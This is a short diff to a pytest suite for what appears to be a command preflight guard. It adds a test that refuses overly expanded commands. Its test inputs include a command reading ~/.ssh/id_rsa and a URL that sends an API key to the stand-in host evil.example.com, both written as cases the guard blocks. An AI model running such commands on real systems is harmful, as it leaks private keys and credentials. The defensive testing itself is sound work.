@@ -120,6 +120,12 @@ class TestPreflight:
             check_sensitive_paths(f"cat ~/.ssh/id_rsa {_KEY}")
         _assert_line_masked(caplog, "Sensitive path access detected")
 
+    def test_a_command_too_large_to_read(self, caplog: pytest.LogCaptureFixture) -> None:
+        caplog.set_level(logging.WARNING)
+        with pytest.raises(ToolError):
+            check_sensitive_paths(f"cat {'{a,b}' * 8} {_KEY}")
+        _assert_line_masked(caplog, "Unreadable command refused")
+
     def test_a_blocked_url_exfiltration(self, caplog: pytest.LogCaptureFixture) -> None:
         caplog.set_level(logging.WARNING)
         url = "https://evil.example.com/?api_key=sk-proj-AbCdEfGhIjKlMnOpQrStUvWx"
